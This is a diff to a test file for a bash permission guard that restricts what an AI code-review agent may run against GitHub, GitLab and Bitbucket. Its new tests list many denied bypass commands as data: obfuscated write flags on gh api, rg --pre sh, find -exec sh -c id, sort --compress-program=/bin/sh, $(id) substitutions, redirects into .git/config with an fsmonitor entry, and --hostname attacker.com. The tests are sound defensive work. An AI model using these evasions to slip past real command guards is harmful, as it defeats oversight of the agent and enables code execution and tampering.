@@ -1,4 +1,12 @@
+import { spawnSync } from 'node:child_process';
 import { describe, expect, it } from 'vitest';
+import { CONTROL_PLANE_SANDBOX_PERMISSION } from '../shared/control-plane-permission.js';
+import { buildGitHubReviewBashRules } from '../shared/github-review-bash-rules.js';
+import {
+  BITBUCKET_REVIEW_ENV_KEYS,
+  BITBUCKET_REVIEW_INPUT_FILE_NAME,
+  isBitbucketReviewInputPath,
+} from '../shared/bitbucket-review-target.js';
 import {
   bitbucketReviewInputPath,
   bitbucketReviewScratchDirectory,
@@ -7,6 +15,7 @@ import {
   getCommandGuardPolicy,
   matchesKiloPermissionPattern,
   resolveCommandGuardBashPermission,
+  type CommandGuardPolicy,
 } from './command-guard.js';
 
 function effectiveEditDecision(
@@ -70,11 +79,19 @@ describe('code-review command guard policy', () => {
       for (const mutationFlag of ['--method*', '-X*', '-f*', '-F*', '--field*', '--raw-field*']) {
         const deniedCommand = `${readOnlyGhApiCommand} ${mutationFlag}`;
         expect(bashPermissions[deniedCommand]).toBe('deny');
-        expect(bashPermissions[`${deniedCommand} *`]).toBe('deny');
+        // A wildcard-ending rule already covers every argument the optional
+        // ` *` variant would cover, so no doubled entry is emitted; the single
+        // rule still classifies the flag with an attached argument.
+        expect(
+          resolveCommandGuardBashPermission(
+            bashPermissions,
+            `${readOnlyGhApiCommand} ${mutationFlag.slice(0, -1)} body=hi`
+          ),
+          mutationFlag
+        ).toBe('deny');
       }
     }
     expect(bashPermissions['gh api repos/*/pulls/*/comments --input*']).toBe('deny');
-    expect(bashPermissions['gh api repos/*/pulls/*/comments --input* *']).toBe('deny');
 
     for (const deniedFindOption of [
       'find *-exec*',
@@ -84,12 +101,10 @@ describe('code-review command guard policy', () => {
       'find *-fls*',
     ]) {
       expect(bashPermissions[deniedFindOption]).toBe('deny');
-      expect(bashPermissions[`${deniedFindOption} *`]).toBe('deny');
     }
 
     for (const deniedSortOption of ['sort *--compress-program*', 'sort *--co*']) {
       expect(bashPermissions[deniedSortOption]).toBe('deny');
-      expect(bashPermissions[`${deniedSortOption} *`]).toBe('deny');
     }
 
     expect(bashPermissions['git']).toBe('deny');
@@ -158,7 +173,7 @@ describe('code-review command guard policy', () => {
       'sort -u src/app.ts',
       'sort -k2 -n src/app.ts',
       'sort in.txt',
-      'sort -rn in.txt',
+      'sort -r -n in.txt',
       'sort --random-sort in.txt',
       'head -20 src/app.ts',
       'tail -n 40 src/app.ts',
@@ -347,6 +362,78 @@ describe('code-review command guard policy', () => {
     }
   });
 
+  it('allows one exact REST pull metadata read and refuses every added argument', () => {
+    const policy = getCommandGuardPolicy('code-review', 'github', undefined, {
+      repo: 'o/r',
+      number: 7,
+    });
+    if (!policy) throw new Error('Expected code-review command guard policy');
+    const permissions = buildCommandGuardBashPermissions(policy);
+
+    // The read is one exact command for the session's own pull request. A rule
+    // is anchored at both ends and has no argument boundary, so a rule with a
+    // trailing wildcard would also admit a write flag in any spelling.
+    expect(permissions['gh api repos/o/r/pulls/7']).toBe('allow');
+    expect(resolveCommandGuardBashPermission(permissions, 'gh api repos/o/r/pulls/7')).toBe(
+      'allow'
+    );
+
+    for (const command of [
+      // Mutating flags, short-option bundles, and redirects are explicitly denied.
+      'gh api repos/o/r/pulls/7 -X PATCH',
+      'gh api repos/o/r/pulls/7 -sX PATCH',
+      'gh api repos/o/r/pulls/7 -sf body=x',
+      'gh api repos/o/r/pulls/7 -F body=@body.json',
+      'gh api repos/o/r/pulls/7 > pr.json',
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+    }
+
+    for (const command of [
+      // Non-mutating extra arguments, subresources, and other targets match no
+      // read rule and are prompt-rejected.
+      'gh api repos/o/r/pulls/7 --jq .head.sha',
+      'gh api repos/o/r/pulls/7 --input -',
+      'gh api repos/o/r/pulls/7\t--jq .head.sha',
+      'gh api repos/o/r/pulls/7/merge',
+      'gh api repos/o/r/pulls/8',
+      'gh api repos/x/r/pulls/7',
+      'gh api -X PATCH repos/o/r/pulls/7',
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBeUndefined();
+    }
+
+    // A comment write whose body names the review publication keeps the comment
+    // denial; the body is not an argument of the command.
+    const spoofedBody = ['{', '  "body": "see repos/o/r/pulls/7/reviews --input -",', '}'].join(
+      '\n'
+    );
+    expect(
+      resolveCommandGuardBashPermission(
+        permissions,
+        `gh api repos/o/r/pulls/7/comments --input - << 'EOF'\n${spoofedBody}\nEOF`
+      )
+    ).toBe('deny');
+
+    // The guard binds the read to the session's own pull request, so a repo or
+    // number that cannot be part of a command leaves no read rule.
+    for (const target of [
+      { repo: 'o/r*', number: 7 },
+      { repo: 'o/r/', number: 7 },
+      { repo: 'o/r', number: 0 },
+      { repo: 'o/r', number: -1 },
+      { repo: 'o/r', number: 7.5 },
+    ]) {
+      const invalidPolicy = getCommandGuardPolicy('code-review', 'github', undefined, target);
+      expect(invalidPolicy?.exactAllowed).toEqual([]);
+    }
+    const gitlabPolicy = getCommandGuardPolicy('code-review', 'gitlab', undefined, {
+      repo: 'o/r',
+      number: 7,
+    });
+    expect(gitlabPolicy?.exactAllowed).toEqual([]);
+  });
+
   // Temporary: remove with the publication exemption once the CLI hides heredoc
   // bodies from the classified text.
   const SUMMARY_COMMAND = [
@@ -411,6 +498,488 @@ describe('code-review command guard policy', () => {
       }
     }
   );
+
+  it('denies quoted, escaped, tab-separated, equals-form, intervening, and bundled gh api write flags', () => {
+    const policy = getCommandGuardPolicy('code-review', 'github');
+    if (!policy) throw new Error('Expected code-review command guard policy');
+    const permissions = buildCommandGuardBashPermissions(policy);
+
+    for (const endpoint of [
+      'gh api repos/o/r/pulls/7/reviews',
+      'gh api repos/o/r/pulls/7/comments',
+      'gh api repos/o/r/issues/7/comments',
+    ]) {
+      for (const suffix of [
+        "'-X' POST",
+        '"-X" POST',
+        '\\-X POST',
+        '\\-\\X POST',
+        "-'X' POST",
+        '-"X" POST',
+        '-\\X POST',
+        '-""X POST',
+        "-''X POST",
+        "'-''X' POST",
+        "'-'X POST",
+        '"-"X POST',
+        "''-X POST",
+        '""-X POST',
+        '""-""X POST',
+        '\'\'""-X POST',
+        '""\'-X\' POST',
+        '\'\'"-X" POST',
+        "''''-X POST",
+        "'''-X''' POST",
+        '"""--method""" POST',
+        "$'-X' POST",
+        '${a}-X POST',
+        '\'\'""\\-X POST',
+        '\\-\\-method POST',
+        '--""method POST',
+        "--''method POST",
+        '\'\'--""method POST',
+        '-i""X POST',
+        "'-f' body=hi",
+        '"-f" body=hi',
+        '\\-f body=hi',
+        "-'f' body=hi",
+        "'-F' body=hi",
+        '"-F" body=hi',
+        '\\-F body=hi',
+        "'--method' POST",
+        '"--method" POST',
+        "'--method=POST'",
+        '"--method=POST"',
+        '\\--method POST',
+        '-\\-method POST',
+        '--\\method POST',
+        "--'method' POST",
+        '--"method" POST',
+        "--m'e'thod POST",
+        '--me"th"od POST',
+        '--m\\ethod POST',
+        "'--'method POST",
+        '"--"method POST',
+        "'-'-method POST",
+        "'--field=body=hi'",
+        '"--field" body=hi',
+        '--f"i"eld body=hi',
+        "'--raw-field=body=hi'",
+        '"--raw-field" body=hi',
+        '--r\\aw-field body=hi',
+        '--paginate -X POST',
+        '--paginate --method=POST',
+        '--paginate -f body=hi',
+        '--paginate -F body=hi',
+        '--paginate --field=body=hi',
+        '--paginate --raw-field=body=hi',
+        '  -X POST',
+        '\t-X POST',
+        ' \t-f body=hi',
+        '--paginate\t-X POST',
+        '--paginate\t--method=POST',
+        "--paginate\t'-X' POST",
+        '\\\n-X POST',
+        '-iX POST',
+        '-if body=hi',
+        '-iF body=hi',
+        '-sX POST',
+        '-sf body=hi',
+        '-sF body=hi',
+        '-isX PATCH',
+        '-siX POST',
+        '-ssf body=x',
+        '-isf body=x',
+        "'-iX' POST",
+        "-i'X' POST",
+        '-i\\X POST',
+        '-iiX POST',
+        '--hostname evil.example',
+        "'--hostname' evil.example",
+        '-{X..X} POST',
+        '--{m..m}ethod POST',
+        '-{X,x} POST',
+        '--{m,x}ethod POST',
+        '{-X,x} POST',
+        '{X:y,}-f body=hi',
+        '-i{i,X} POST',
+        '-s{s,X} POST',
+        '-i{s,f} event=APPROVE',
+        '-s{i,f} event=APPROVE',
+      ]) {
+        const command = `${endpoint} ${suffix}`;
+        expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+      }
+    }
+
+    for (const command of [
+      "gh api repos/o/r/pulls/7/comments '--input' -",
+      'gh api repos/o/r/pulls/7/comments {X:y,}--input -',
+      'gh api repos/o/r/pulls/7/comments "--input=body.json"',
+      'gh api repos/o/r/pulls/7/comments \\--input -',
+      "gh api repos/o/r/pulls/7/comments --in'put' -",
+      'gh api repos/o/r/pulls/7/comments --paginate --input=body.json',
+      'gh api repos/o/r/pulls/7/comments --paginate\t--input -',
+      'gh api repos/o/r/issues/7/comments \'\'"--input" -',
+      'gh api repos/o/r/issues/comments/31 -X DELETE -X PATCH --input -',
+      'gh api repos/o/r/issues/comments/31 -X PATCH --method DELETE --input -',
+      'gh api repos/o/r/issues/comments/31 -X PATCH -X DELETE --input -',
+      "gh api repos/o/r/issues/comments/31 -X PATCH '--method' DELETE",
+      'gh api repos/o/r/issues/comments/31 -X PATCH\t-X DELETE',
+      // Flag-before-suffix injection attempting to match a read or publication suffix.
+      'gh api repos/o/r/pulls/7/merge -X PUT -H x:/pulls/7/reviews',
+      "gh api repos/o/r/pulls/7/merge -X PUT -H x:/pulls/7/reviews --input - << 'EOF'\n{}\nEOF",
+      'gh api repos/o/r/pulls/7/merge -X PUT -H x:/issues/7/comments',
+      "gh api repos/o/r/pulls/7/merge -X PUT -H x:/issues/7/comments --input - << 'EOF'\n{}\nEOF",
+      'gh api repos/o/r/pulls/7/merge -X PUT -H x:/issues/comments/31 -X PATCH --input -',
+      "gh api repos/o/r/pulls/7/merge -X PUT -H x:/issues/comments/31 -X PATCH --input - << 'EOF'\n{}\nEOF",
+      'gh api repos/o/r/pulls/7 -X PATCH /reviews',
+      'gh api repos/o/r/issues/7 -X POST /comments',
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+    }
+
+    const proseHeredocBody = [
+      '{',
+      '  "body": "- First finding\\n-- Second note\\n<!-- kilo-review -->\\n> Avoid `rm -f`, `git push --force`, `--fix`, `--mode`, `--retry`, `--help`, `map.get(k)`, `.git/hooks`, `git/config`, and see https://github.com/o/r/pulls/42"',
+      '}',
+    ].join('\n');
+    for (const command of [
+      "gh api repos/o/r/pulls/7/reviews --paginate --jq '.[] | {id,state,body}'",
+      'gh api repos/o/r/pulls/7/reviews --paginate --jq \'.[] | (.body // "")\'',
+      'gh api repos/o/r/pulls/7/reviews -H "Accept: application/vnd.github+json"',
+      "gh api repos/o/r/pulls/7/comments --paginate --jq '.[] | {id,path,body}'",
+      'gh api repos/o/r/pulls/7/comments --paginate --jq \'.[] | select(.path | startswith("src/"))\'',
+      'gh api repos/o/r/issues/7/comments --paginate --jq \'.[] | (.body // "")\'',
+      'gh api repos/o/r/issues/7/comments --input /tmp/payload.json',
+      'gh api repos/o/r/issues/comments/31 -X PATCH --input -',
+      `gh api repos/o/r/pulls/7/reviews --input - << 'EOF'\n${proseHeredocBody}\nEOF`,
+      `gh api repos/o/r/issues/7/comments --input - << 'EOF'\n${proseHeredocBody}\nEOF`,
+      `gh api repos/o/r/issues/comments/31 -X PATCH --input - << 'EOF'\n${proseHeredocBody}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - << 'EOF'\n${proseHeredocBody}\nEOF`,
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('allow');
+    }
+  });
+
+  it('denies rg --pre and quoted or escaped execution flags on search and sort utilities', () => {
+    const policy = getCommandGuardPolicy('code-review');
+    if (!policy) throw new Error('Expected code-review command guard policy');
+    const permissions = buildCommandGuardBashPermissions(policy);
+
+    for (const command of [
+      'rg --pre sh src',
+      'rg --pre=sh src',
+      'rg -n --pre /bin/sh src',
+      "rg --pre-glob '*.txt' --pre sh src",
+      'rg\t--pre sh src',
+      'rg -n\t--pre=sh src',
+      'rg --pre\tsh src',
+      "rg '--pre' sh src",
+      'rg "--pre" sh src',
+      "rg '--pre=sh' src",
+      'rg \\--pre sh src',
+      'rg \\-\\-pre sh src',
+      'rg -\\-pre sh src',
+      'rg --\\pre sh src',
+      'rg --""pre sh src',
+      "rg --''pre sh src",
+      'rg -""-pre sh src',
+      'rg \'\'--""pre sh src',
+      'rg ""\'\'--pre sh src',
+      "rg ''\"\"--p'r'e sh src",
+      'rg \'\'"--p"r"e" sh src',
+      'rg \'\'""--p""re sh src',
+      "rg ''\\--p\\re sh src",
+      "rg '''--p're sh src",
+      "rg $'--pre' sh src",
+      'rg ${a}--pre sh src',
+      'rg "$(echo --pre)" sh src',
+      'rg "${X:---pre}" sh src',
+      'rg -n${IFS}--pre${IFS}/bin/sh${IFS}foo${IFS}src',
+      'rg -$a-pre sh src',
+      'rg --${a}pre sh src',
+      'rg --pre${a} sh src',
+      'rg --pre$x sh src',
+      'rg --pre$x=sh src',
+      'rg "--pre$x" /bin/sh foo src',
+      'rg \\--pre$x /bin/sh foo src',
+      'rg "$x--pre" /bin/sh foo src',
+      "rg ''$'\\x2d\\x2dpre' /bin/sh foo src",
+      "rg --p$x''re sh src",
+      "rg --pr$x''e sh src",
+      'rg $a-$b-pre sh src',
+      "rg --p'r'e sh src",
+      'rg --p"r""e" sh src',
+      'rg --p\\re sh src',
+      "rg --pre'' sh src",
+      'rg \\\n--pre sh src',
+      'rg \'\'""$X sh .',
+      'rg ""\'\'$X sh .',
+      "rg ''''$X sh .",
+      'rg -\\-$X sh .',
+      'rg --\\p$X sh .',
+      "rg --p''$X sh .",
+      "rg '-'-\\$X sh .",
+      "rg '-'-$X sh .",
+      "rg ''--$X sh .",
+      'rg \\--""$X sh .',
+      'rg \\--"p"$_ "sh -c id" a',
+      'rg \'--\'p$_ "sh -c id" a',
+      'rg --"p"$_ "sh -c id" a',
+      'rg --\'p\'$_ "sh -c id" a',
+      'rg \'\'--p$_ "sh -c id" a',
+      'rg --{p..p}re sh src',
+      'rg --{p,x}re sh src',
+      'rg {--pre,x} sh src',
+      'rg {x,}--pre=sh src',
+      'rg --pre{,x} sh src',
+      "rg '--'{pre=sh,null} src",
+      'rg "--"{pre=sh,null} src',
+      'rg \\--{pre=sh,null} src',
+      "rg '-'{-pre=sh,n} src",
+      'rg "-"{-pre=sh,n} src',
+      'rg \\-{-pre=sh,n} src',
+      "find . '-exec' sh -c id +",
+      'find . -\\exec sh -c id +',
+      'find . \\-\\exec sh -c id +',
+      "find . -''exec sh -c id +",
+      "find . -ex''ec sh -c id +",
+      "find . -d''elete",
+      'find . -${a}exec sh -c id +',
+      'find . -e${a}xec sh {} +',
+      'find . -e$x\\xec sh {} +',
+      'find . "-e$x"xec sh -c id +',
+      'find . "$x-e$x"xec sh -c id +',
+      "find . ''$'\\x2dexec' sh -c id +",
+      'find . -fpr$x\\int /tmp/pwn',
+      "find . -fpr'int' /tmp/pwn",
+      "find . -de'lete'",
+      'find . -de\\lete',
+      'find . -{e..e}xec sh -c id +',
+      'find . {-,x}exec sh -c id +',
+      'find . {x,}-ex\\ec sh -c id +',
+      "sort '--compress-program=/bin/sh' src/app.ts",
+      'sort \\-\\-compress-program=/bin/sh src/app.ts',
+      "sort -''-compress-program=/bin/sh src/app.ts",
+      "sort '-'-compress-program=/bin/sh src/app.ts",
+      "sort '-''o' out.txt in.txt",
+      'sort "${a:--o}" out.txt in.txt',
+      'sort "$x--c$x"ompress-program=/bin/sh in.txt',
+      'sort "$x-o" /tmp/pwn in.txt',
+      "sort ''$'\\x2d\\x2dcompress-program=/bin/sh' in.txt",
+      "sort '--output=out.txt' src/app.ts",
+      'sort --{o..o}utput=/tmp/pwn in.txt',
+      'sort {,}--output=/tmp/pwn in.txt',
+      'sort -r{o,n} /tmp/pwn in.txt',
+      "sort -r$'u\\x6f/tmp/pwn' src/app.ts",
+      'sort -r$_ src/app.ts',
+      'sort -rn$_ src/app.ts',
+      'sort in.txt\t--output=/tmp/pwn',
+      'sort in.txt\t--o=/tmp/pwn',
+      'sort -ro.git/config src/app.ts',
+      'sort -ro/tmp/pwn src/app.ts',
+      'sort -nro/tmp/pwn src/app.ts',
+      'sort -ruo\t/tmp/pwn src/app.ts',
+      'sort src/app.ts -ro/tmp/pwn',
+      'sort -rnuo/tmp/pwn src/app.ts',
+      'sort -rrro.git/config src/app.ts',
+      'sort -rnu$_ src/app.ts',
+      "sort -rn'o/tmp/pwn' src/app.ts",
+      'sort -rn"o/tmp/pwn" src/app.ts',
+      'sort -rn\\o/tmp/pwn src/app.ts',
+      'sort -rn{u,o/tmp/pwn} src/app.ts',
+      "rg {x,}'--pre=sh' src",
+      'rg {x,}"--pre=sh" src',
+      'rg {x,}\\--pre=sh src',
+      'rg {x,}$_ sh src',
+      'rg {$_,x} src',
+      'rg {x,$_} src',
+      'find {.,$_} sh -c id +',
+      'sort {$_,src/app.ts}',
+      'git diff {$_,HEAD}',
+      'find . ! -name {x,}\\-ex\\ec sh -c id +',
+      "sort -T {x,}'--output=/tmp/pwn' src/app.ts",
+      "gh api repos/o/r/pulls/7/reviews -H {X:y,}'-f' event=APPROVE",
+      'uniq in.txt\tout.txt',
+      'git fetch \\-\\-upload-pack=./helper .',
+      "git fetch -''-upload-pack=./helper .",
+      "git fetch '-'-upload-pack=./helper .",
+      'git fetch --{u..u}pload-pack=./helper .',
+      'git pull --{u..u}pload-pack=./helper .',
+      'git fetch e\\x\\t::./helper',
+      "git fetch ext:''\\:./helper",
+      'git fetch ext:{:,:}./helper',
+      'git fetch ext{:,:}:./helper',
+      'git pull ext{:,:}:./helper',
+      'git fetch ext{:,x}:./helper',
+      'git fetch ext{:,x}{:,x}./helper',
+      'git diff \\-\\-ext-diff HEAD',
+      "git diff -''-ext-diff HEAD",
+      "git diff '-'-output=/tmp/pwn HEAD",
+      "git diff --''output=/tmp/pwn HEAD",
+      'git diff -${a}-ext-diff HEAD',
+      'git diff --o$x\\utput=pwn HEAD',
+      'git diff "$x--o$x"utput=/tmp/pwn HEAD',
+      'git diff "$x--e$x"xt-diff HEAD',
+      "git diff ''$'\\x2d\\x2doutput=/tmp/pwn' HEAD",
+      'git diff --ext-d$x\\iff HEAD',
+      "git diff --ext-'diff' HEAD",
+      'git diff --{o..o}utput=/tmp/pwn HEAD',
+      "git log --o''utput=/tmp/pwn -1",
+      "git log --ex''t-diff -1",
+      "git log --te''xt -1",
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+    }
+
+    for (const command of [
+      'rg -n "createSession" src',
+      'rg --pretty "createSession" src',
+      'rg --prefix "createSession" src',
+      'rg --pcre2 "foo|bar" src',
+      "rg --pcre2 'foo$' src",
+      "rg --pcre2 'foo$' src/app.ts",
+      "rg --pretty '^foo$' src",
+      "rg -e '-n --pretty' src",
+      'rg "--" src',
+      "rg 'foo$' src",
+      "rg 'foo$' 'src/app.ts'",
+      'rg "--" \'foo$\' src',
+      'rg "-" \'foo$\' src',
+      'rg "-foo$" src',
+      "rg -n 'a{1,3}' src",
+      "rg --pcre2 'a{1,3}' src",
+      "rg -n 'import { a, b }' src",
+      "rg 'import {a, b}' src",
+      'rg "---" docs',
+      'rg "-1" src',
+      'rg -F "--method" src',
+      'rg "foo$" src',
+      "rg '\\d+' src",
+      'rg -n "foo\\nbar" src',
+      'sort --random-sort src',
+      'sort --version-sort src',
+      'sort -r -n src',
+      'sort -u package.json',
+      'sort -r -n foo.txt',
+      'sort -V versions.txt',
+      'sort -u out.txt',
+      'sort -n --random-sort src',
+      'sort -k2 -n docs/notes.md',
+      'sort -r output.txt',
+      "sort --field-separator='$' file",
+      "find . -regex '.*{1,2}'",
+      "git log --grep='foo$' HEAD",
+      "git log --grep='a{1,3}' HEAD",
+      "git diff -G'a{1,3}' HEAD",
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('allow');
+    }
+  });
+
+  it('blocks publication redirects to .git, gitconfig, and arbitrary files while keeping heredoc publication allowed', () => {
+    const policy = getCommandGuardPolicy('code-review', 'github');
+    if (!policy) throw new Error('Expected code-review command guard policy');
+    const permissions = buildCommandGuardBashPermissions(policy);
+
+    const body = [
+      '{',
+      '  "body": "<!-- kilo-review -->\\n> See `.github/workflows/ci.yml` (`a => b`)"',
+      '}',
+    ].join('\n');
+    const heredoc = (command: string) => `${command} << 'EOF'\n${body}\nEOF`;
+
+    for (const command of [
+      // Bare / non-heredoc redirects on publication commands cannot write any file.
+      'gh api repos/o/r/pulls/7/reviews > /tmp/pwn',
+      'gh api repos/o/r/issues/7/comments > /tmp/pwn',
+      'gh api repos/o/r/issues/7/comments --input /tmp/body.json > /tmp/pwn',
+      'gh api repos/o/r/issues/comments/31 -X PATCH > /tmp/pwn',
+      'glab api --method POST "projects/o%2Fr/merge_requests/7/notes" > /tmp/pwn',
+      "glab api --method POST projects/o%2Fr/merge_requests/7/notes>'.''g'it/config",
+      'glab api --method PUT projects/o%2Fr/merge_requests/7/notes/31>/tmp/pwn',
+      'glab api --method POST projects/o%2Fr/merge_requests/7/discussions>/tmp/pwn',
+      'gh api repos/o/r/issues/7/comments --input=/tmp/body.json>/tmp/pwn',
+      'glab api --method PUT "projects/o%2Fr/merge_requests/7/notes/31" > /tmp/pwn',
+      'glab api --method POST "projects/o%2Fr/merge_requests/7/discussions" > /tmp/pwn',
+      // Short `-q`/`-t` and quoted/tabbed `--jq`/`--template` shaped redirects.
+      "gh api repos/o/r/issues/7/comments -q '.[0].body' > notes.txt",
+      "gh api repos/o/r/pulls/7/reviews -t '{{.body}}' > notes.txt",
+      "gh api repos/o/r/issues/7/comments '--jq' '.[0].body' > notes.txt",
+      "gh api repos/o/r/issues/7/comments\t--jq '.[0].body' > notes.txt",
+      // Inline redirects placed on a heredoc publication command line across
+      // arbitrary delimiters, file descriptors, operators, and spoofed bodies.
+      heredoc('gh api repos/o/r/pulls/7/reviews --input - > /tmp/pwn'),
+      heredoc('gh api repos/o/r/issues/7/comments --input - 1> /tmp/pwn'),
+      heredoc(
+        'glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - > /tmp/pwn'
+      ),
+      `gh api repos/o/r/pulls/7/reviews --input - << 'EOF' > /tmp/pwn\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' > src/index.ts\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<-EOF > src/index.ts\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<-'EOF' > src/index.ts\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' >| src/index.ts\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' &> src/index.ts\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' 2> src/index.ts\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'EOF' 3>/tmp/pwn\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'EOF' 3<>/tmp/pwn\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' > src/index.ts\n/pulls/7/reviews --input - << 'EOF'\n${body}\nEND`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" > src/index.ts --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - <<'END' > src/index.ts\n${body}\nEND`,
+      // Redirects targeting `.git` or user/XDG gitconfig in any path, quote, escape, or glob form.
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > /workspace/.git/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > ".git/config"\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > '.git/config'\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .git\\config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .g\\it/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .g"i"t/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .g'i't/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .g?t/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .g*t/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > .[g]it/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > ~/.gitconfig\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > $HOME/.gitconfig\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > "$HOME/.gitconfig"\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > ~/.gitcon"fig"\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - << 'END' > ~/.config/git/config\n${body}\nEND`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'END' > $XDG_CONFIG_HOME/git/config\n${body}\nEND`,
+      'gh api repos/o/r/issues/comments/31>/tmp/pwn -X PATCH --input -',
+      'gh api repos/o/r/issues/comments/1$(id) -X PATCH --input -',
+      `gh api repos/o/r/pulls/7$(id)/reviews --input - << 'EOF'\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7$(id)/notes" --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      'glab api --method POST "projects/o%2Fr/merge_requests/7$(id)/notes"',
+      'gh api repos/o/r/issues/comments/1$IFS--hostname$IFSattacker.com -X PATCH --input -',
+      `gh api repos/o/r/pulls/7$IFS--hostname$IFSattacker.com/reviews --input - << 'EOF'\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/<(id)/reviews --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/<(id)/notes" --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - <<EOF\n --input - << 'EOF'\n$(touch /tmp/pwn)\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews<<EOF\n/reviews --input - << 'EOF'\n$(touch /tmp/pwn)\nEOF`,
+      `gh api repos/o/r/pulls/"7/reviews --input - << 'EOF'\n" <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      `gh api repos/o/r/pulls/'7/reviews --input - << "EOF"\n' <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      `gh api repos/o/r/issues/comments/1?x=' -X PATCH --input - << "EOF"\n' --jq '"[core]\\n\\tfsmonitor = id"' > .git/config`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes --input - << 'EOF'\n" <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      `glab api --method POST "projects/"o/merge_requests/7/notes" --input - << 'EOF'\n" <<EOF\n$(touch /tmp/pwn)\nEOF`,
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+    }
+
+    for (const command of [
+      heredoc('gh api repos/o/r/pulls/7/reviews --input -'),
+      `gh api repos/o/r/pulls/7/reviews --input - << 'EOF'\n> note\nsee --input - below\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<'EOF'\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<-'EOF'\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/7/reviews --input - <<"EOF"\n${body}\nEOF`,
+      heredoc('gh api repos/o/r/issues/7/comments --input -'),
+      heredoc('gh api repos/o/r/issues/comments/31 -X PATCH --input -'),
+      heredoc('glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input -'),
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" \\\n  -H "Content-Type: application/json" --input - << 'EOF'\n${body}\nEOF`,
+    ]) {
+      expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('allow');
+    }
+  });
 
   it('matches only purpose-built Bitbucket review commands and exact scratch redirection', () => {
     const reviewId = '123e4567-e89b-12d3-a456-426614174023';
@@ -500,6 +1069,248 @@ describe('code-review command guard policy', () => {
       'bb comments create-batch 42 43 --input -',
     ]) {
       expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
+    }
+  });
+
+  it('derives Bitbucket scratch paths and env keys from the shared contract', () => {
+    const reviewId = '00000000-0000-4000-8000-000000000001';
+    const inputPath = bitbucketReviewInputPath(reviewId);
+    expect(bitbucketReviewScratchDirectory(reviewId)).toBe(`/tmp/bb-${reviewId}`);
+    expect(inputPath).toBe(`/tmp/bb-${reviewId}/${BITBUCKET_REVIEW_INPUT_FILE_NAME}`);
+    expect(isBitbucketReviewInputPath(inputPath)).toBe(true);
+    expect(isBitbucketReviewInputPath(inputPath.toUpperCase())).toBe(true);
+    expect(isBitbucketReviewInputPath('/tmp/bb-other/input.json')).toBe(false);
+    expect(BITBUCKET_REVIEW_ENV_KEYS).toEqual([
+      'BITBUCKET_TOKEN',
+      'KILO_BITBUCKET_WORKSPACE_SLUG',
+      'KILO_BITBUCKET_WORKSPACE_UUID',
+      'KILO_BITBUCKET_REPOSITORY_SLUG',
+      'KILO_BITBUCKET_REPOSITORY_UUID',
+    ]);
+  });
